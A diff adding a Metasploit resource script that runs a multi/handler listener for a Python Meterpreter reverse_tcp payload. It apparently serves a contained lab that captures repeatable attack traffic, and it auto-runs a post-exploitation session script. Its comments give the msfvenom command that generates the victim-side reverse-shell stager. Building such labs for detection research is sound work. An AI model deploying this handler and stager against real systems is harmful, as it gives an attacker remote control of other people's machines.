@@ -1,0 +1,26 @@
+# Metasploit resource script: the operator (multi/handler) for the Linux/Python Meterpreter
+# reverse_tcp reference lab. msfconsole runs it with: msfconsole -q -n -r /lab/operator.rc
+#
+# The scripted post-exploitation sequence runs automatically once the session opens
+# (AutoRunScript -> operator_session.rc), so the captured traffic is repeatable. LHOST is the
+# operator service's own address on the internal lab network; the victim dials back to it.
+#
+# The stager the victim runs is generated on this host, once, into ./payload (it stays here):
+#   msfvenom -p python/meterpreter/reverse_tcp LHOST=generator LPORT=4444 -f raw -o payload/stager.py
+# (LHOST=generator resolves to the operator container on the lab network.)
+
+setg LHOST generator
+setg LPORT 4444
+
+use exploit/multi/handler
+set PAYLOAD python/meterpreter/reverse_tcp
+set LHOST generator
+set LPORT 4444
+set ExitOnSession false
+set AutoRunScript multi_console_command -rc /lab/operator_session.rc
+exploit -j -z
+
+# Give the victim time to connect and the session script to finish, then stop. CYBERLAB_TIMEOUT
+# bounds the whole run; the generator must exit so 'cyberlab run' proceeds to teardown and capture.
+sleep 45
+exit -y
